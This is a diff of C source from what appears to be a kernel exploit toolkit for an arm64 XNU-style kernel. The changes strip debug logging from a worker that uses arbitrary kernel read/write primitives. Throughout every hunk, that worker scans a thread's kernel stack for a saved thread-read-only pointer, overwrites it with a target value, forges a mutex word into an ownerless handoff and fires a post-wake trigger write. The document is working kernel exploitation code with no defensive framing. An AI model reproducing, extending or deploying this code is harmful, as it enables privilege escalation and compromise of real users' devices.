@@ -252,24 +252,21 @@ void RCDuoWorkerIOClose(RCDuoWorkerIO* io) {
     memset(io, 0, sizeof(*io));
 }
 
-static BOOL RCIOWorkerRead64(uint64_t address, uint64_t* value, const char* phase) {
-    fprintf(stderr, "RC DUO WORKER_IO script_read phase=%s address=0x%016llx state=begin\n", phase, address);
-    int status = krw_kreadbuf(address, value, sizeof(*value));
-    fprintf(stderr, "RC DUO WORKER_IO script_read phase=%s address=0x%016llx state=done status=%d value=0x%016llx\n", phase, address, status, status == KRWStatusOK ? *value : 0);
-    return status == KRWStatusOK;
+static BOOL RCIOWorkerRead64(uint64_t address, uint64_t* value) {
+    return krw_kreadbuf(address, value, sizeof(*value)) == KRWStatusOK;
 }
 
 static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernelSP, uint64_t dummyTro, uint64_t masks, uint64_t* troSlot, uint64_t* maskSlot) {
     const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
     if (o->arm_kernel_saved_state_sp < 0x10) return NO;
     uint64_t rawFP = 0;
-    if (!RCIOWorkerRead64(savedState + o->arm_kernel_saved_state_sp - 0x10, &rawFP, "saved-fp")) return NO;
+    if (!RCIOWorkerRead64(savedState + o->arm_kernel_saved_state_sp - 0x10, &rawFP)) return NO;
     uint64_t fp = RCDemoPointerForAccess(rawFP);
     for (unsigned frame = 0; frame < 16; ++frame) {
         if (!RCDemoKernelPointer(fp) || fp <= kernelSP || fp - kernelSP > 0x4000) break;
         uint64_t spill = fp - 0x48;
         uint64_t value = 0;
-        if (!RCIOWorkerRead64(spill, &value, "frame-spill")) return NO;
+        if (!RCIOWorkerRead64(spill, &value)) return NO;
         if (value == dummyTro) {
             uint64_t foundMask = 0;
             unsigned matches = 0;
@@ -277,7 +274,7 @@ static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernel
                 uint64_t address = spill + delta;
                 if (address == spill) continue;
                 uint64_t candidate = 0;
-                if (!RCIOWorkerRead64(address, &candidate, "frame-mask")) return NO;
+                if (!RCIOWorkerRead64(address, &candidate)) return NO;
                 if (candidate == masks) {
                     foundMask = address;
                     ++matches;
@@ -289,7 +286,7 @@ static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernel
             return YES;
         }
         uint64_t previous = 0;
-        if (!RCIOWorkerRead64(fp, &previous, "previous-frame")) return NO;
+        if (!RCIOWorkerRead64(fp, &previous)) return NO;
         uint64_t next = RCDemoPointerForAccess(previous);
         if (next <= fp) break;
         fp = next;
@@ -301,11 +298,9 @@ static int RCIOWorkerRestorePostWake(const RCDuoTROPostWakePlan* postWake) {
     int finalStatus = KRWStatusOK;
     for (unsigned i = 0; i < 2; ++i) {
         int status = krw_kwrite64_exact(postWake->restoreAddress[i], postWake->restoreValue[i]);
-        fprintf(stderr, "RC DUO WORKER_IO post_wake_restore index=%u address=0x%016llx value=0x%016llx status=%d\n", i, postWake->restoreAddress[i], postWake->restoreValue[i], status);
         if (status != KRWStatusOK && finalStatus == KRWStatusOK) finalStatus = status;
     }
     int quiesceStatus = krw_transport_quiesce(180000);
-    fprintf(stderr, "RC DUO WORKER_IO post_wake_restore_quiesce status=%d\n", quiesceStatus);
     if (quiesceStatus != KRWStatusOK && finalStatus == KRWStatusOK) finalStatus = quiesceStatus;
     return finalStatus;
 }
@@ -342,10 +337,7 @@ static void* RCIOWorkerTROScript(void* rawState) {
         RCIOMarkDone(state);
         return NULL;
     }
-    fprintf(stderr, "RC DUO WORKER_IO script_plan=PASS helper=0x%016llx dummy=0x%016llx target_tro=0x%016llx mutex=0x%016llx behavior=0x%x flavor=%u post_wake=%d\n", plan.helperThread,
-            plan.dummyThread, plan.targetTro, plan.dummyMutex, plan.behavior, plan.flavor, hasPostWake);
     int status = RCIOWorkerCompleteWord(plan.dummyMutex, plan.ownerCtid);
-    fprintf(stderr, "RC DUO WORKER_IO script_owner status=%d mutex=0x%016llx owner=0x%x\n", status, plan.dummyMutex, plan.ownerCtid);
     RCIOPublish(state, RCIOPhaseOwnerReady, status, NULL);
     if (status != KRWStatusOK) {
         RCIOMarkDone(state);
@@ -359,7 +351,7 @@ static void* RCIOWorkerTROScript(void* rawState) {
         fprintf(stderr, "RC DUO WORKER_IO script_start=TIMEOUT\n");
         int restoreStatus = krw_kwrite64_exact(plan.dummyMutex, 0);
         int drainStatus = krw_transport_quiesce(180000);
-        fprintf(stderr, "RC DUO WORKER_IO script_start_recovery restore=%d drain=%d\n", restoreStatus, drainStatus);
+        (void)restoreStatus;
         if (drainStatus == KRWStatusOK) result.flags |= RCDuoTROResultQuiesced;
         RCIOPublish(state, RCIOPhaseInitialReady, KRWStatusPrimitiveFailed, &result);
         RCIOMarkDone(state);
@@ -374,29 +366,24 @@ static void* RCIOWorkerTROScript(void* rawState) {
     uint32_t failurePhase = 0;
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
         result.phase = 2;
-        if (RCIOWorkerRead64(plan.helperThread + o->thread_machine_kstackptr, &raw, "kstack")) {
+        if (RCIOWorkerRead64(plan.helperThread + o->thread_machine_kstackptr, &raw)) {
             kstack = RCDemoPointerForAccess(raw);
-            if (RCDemoKernelPointer(kstack) && RCIOWorkerRead64(kstack + o->arm_kernel_saved_state_sp, &savedSP, "saved-sp")) {
+            if (RCDemoKernelPointer(kstack) && RCIOWorkerRead64(kstack + o->arm_kernel_saved_state_sp, &savedSP)) {
                 result.kernelSP = RCDemoPointerForAccess(savedSP);
                 if (RCDemoKernelPointer(result.kernelSP)) break;
             }
         }
-        fprintf(stderr, "RC DUO WORKER_IO script_wait_helper attempt=%u raw=0x%016llx\n", attempt, raw);
         usleep(50000);
     }
     if (!RCDemoKernelPointer(result.kernelSP)) goto release_mutex;
     result.phase = 3;
-    if (!RCIOWorkerFindTROStackSignature(kstack, result.kernelSP, plan.dummyTro, plan.masks, &result.troSlot, &maskSlot) || !RCIOWorkerRead64(result.troSlot, &result.savedTro, "saved-tro") ||
-        !RCIOWorkerRead64(maskSlot, &result.savedMask, "saved-mask") || result.savedTro != plan.dummyTro || result.savedMask != plan.masks) {
-        fprintf(stderr, "RC DUO WORKER_IO script_signature=FAIL tro=0x%016llx mask=0x%016llx expected_tro=0x%016llx expected_mask=0x%016llx\n", result.savedTro, result.savedMask, plan.dummyTro,
-                plan.masks);
+    if (!RCIOWorkerFindTROStackSignature(kstack, result.kernelSP, plan.dummyTro, plan.masks, &result.troSlot, &maskSlot) || !RCIOWorkerRead64(result.troSlot, &result.savedTro) ||
+        !RCIOWorkerRead64(maskSlot, &result.savedMask) || result.savedTro != plan.dummyTro || result.savedMask != plan.masks) {
         goto release_mutex;
     }
-    fprintf(stderr, "RC DUO WORKER_IO script_signature=PASS sp=0x%016llx slot=0x%016llx\n", result.kernelSP, result.troSlot);
     result.phase = 4;
     result.flags |= RCDuoTROResultRetargetAttempted;
     status = krw_kwrite64_exact(result.troSlot, plan.targetTro);
-    fprintf(stderr, "RC DUO WORKER_IO script_retarget status=%d slot=0x%016llx\n", status, result.troSlot);
     if (status != KRWStatusOK) goto release_mutex;
     result.flags |= RCDuoTROResultRetargeted;
 
@@ -409,12 +396,10 @@ static void* RCIOWorkerTROScript(void* rawState) {
      * target PC. */
     result.phase = 6;
     status = krw_kwrite64_exact(plan.dummyMutex, UINT64_C(0x0000000040000000));
-    fprintf(stderr, "RC DUO WORKER_IO script_handoff status=%d mutex=0x%016llx post_store_readback=skipped\n", status, plan.dummyMutex);
     if (status != KRWStatusOK) goto complete;
     result.flags |= RCDuoTROResultOwnerless;
     result.phase = 7;
     status = krw_transport_quiesce(180000);
-    fprintf(stderr, "RC DUO WORKER_IO script_quiesce status=%d\n", status);
     if (status == KRWStatusOK) result.flags |= RCDuoTROResultQuiesced;
     success = (result.flags & (RCDuoTROResultRetargeted | RCDuoTROResultOwnerless | RCDuoTROResultQuiesced)) == (RCDuoTROResultRetargeted | RCDuoTROResultOwnerless | RCDuoTROResultQuiesced);
     goto complete;
@@ -427,28 +412,25 @@ release_mutex:
     if (!(result.flags & RCDuoTROResultRetargeted)) failurePhase = result.phase;
     result.phase = 5;
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
-        if (RCIOWorkerRead64(plan.dummyMutex, &mutexWord, "parked-mutex")) {
+        if (RCIOWorkerRead64(plan.dummyMutex, &mutexWord)) {
             uint32_t state = (uint32_t)mutexWord;
             uint32_t owner = state & UINT32_C(0x0fffffff);
             uint32_t flags = state & UINT32_C(0xf0000000);
             uint32_t tails = (uint32_t)(mutexWord >> 32);
             if (owner == plan.ownerCtid && flags == UINT32_C(0x40000000) && tails == 0) break;
         }
-        fprintf(stderr, "RC DUO WORKER_IO script_mutex_wait attempt=%u value=0x%016llx\n", attempt, mutexWord);
         usleep(20000);
     }
     if (((uint32_t)mutexWord & UINT32_C(0x0fffffff)) != plan.ownerCtid || ((uint32_t)mutexWord & UINT32_C(0xf0000000)) != UINT32_C(0x40000000) || (mutexWord >> 32) != 0) goto complete;
     result.phase = 6;
     status = krw_kwrite64_exact(plan.dummyMutex, UINT64_C(0x0000000040000000));
-    fprintf(stderr, "RC DUO WORKER_IO script_handoff status=%d mutex=0x%016llx\n", status, plan.dummyMutex);
     if (status != KRWStatusOK) goto complete;
     // The waiter may consume the ownerless handoff before this read. Both the
     // published ownerless word and the resulting unlocked zero are safe.
-    if (!RCIOWorkerRead64(plan.dummyMutex, &result.mutexReadback, "handoff-readback") || (result.mutexReadback != UINT64_C(0x0000000040000000) && result.mutexReadback != 0)) goto complete;
+    if (!RCIOWorkerRead64(plan.dummyMutex, &result.mutexReadback) || (result.mutexReadback != UINT64_C(0x0000000040000000) && result.mutexReadback != 0)) goto complete;
     result.flags |= RCDuoTROResultOwnerless;
     result.phase = 7;
     status = krw_transport_quiesce(180000);
-    fprintf(stderr, "RC DUO WORKER_IO script_quiesce status=%d\n", status);
     if (status == KRWStatusOK) result.flags |= RCDuoTROResultQuiesced;
     success = (result.flags & (RCDuoTROResultRetargeted | RCDuoTROResultOwnerless | RCDuoTROResultQuiesced)) == (RCDuoTROResultRetargeted | RCDuoTROResultOwnerless | RCDuoTROResultQuiesced);
 
@@ -456,8 +438,6 @@ complete:;
     if (!success && failurePhase) result.phase = failurePhase;
     int finalStatus = success ? KRWStatusOK : KRWStatusPrimitiveFailed;
     if (success && hasPostWake) result.flags |= RCDuoTROResultPostWakeArmed;
-    fprintf(stderr, "RC DUO WORKER_IO script_result status=%d phase=%u flags=0x%x sp=0x%016llx slot=0x%016llx handoff=0x%016llx\n", finalStatus, result.phase, result.flags, result.kernelSP,
-            result.troSlot, result.mutexReadback);
     RCIOPublish(state, RCIOPhaseInitialReady, finalStatus, &result);
     if (!success || !hasPostWake) {
         RCIOMarkDone(state);
@@ -483,11 +463,9 @@ complete:;
     result.phase = 8;
     result.flags &= ~RCDuoTROResultQuiesced;
     finalStatus = krw_kwrite64_exact_noreadback(plan.postWake.triggerAddress, plan.postWake.triggerValue);
-    fprintf(stderr, "RC DUO WORKER_IO post_wake_trigger address=0x%016llx value=0x%016llx status=%d\n", plan.postWake.triggerAddress, plan.postWake.triggerValue, finalStatus);
     if (finalStatus == KRWStatusOK) {
         result.flags |= RCDuoTROResultTriggered;
         finalStatus = krw_transport_quiesce(180000);
-        fprintf(stderr, "RC DUO WORKER_IO post_wake_trigger_quiesce status=%d\n", finalStatus);
         if (finalStatus == KRWStatusOK) result.flags |= RCDuoTROResultQuiesced;
     }
     RCIOPublish(state, RCIOPhaseTriggerReady, finalStatus, &result);
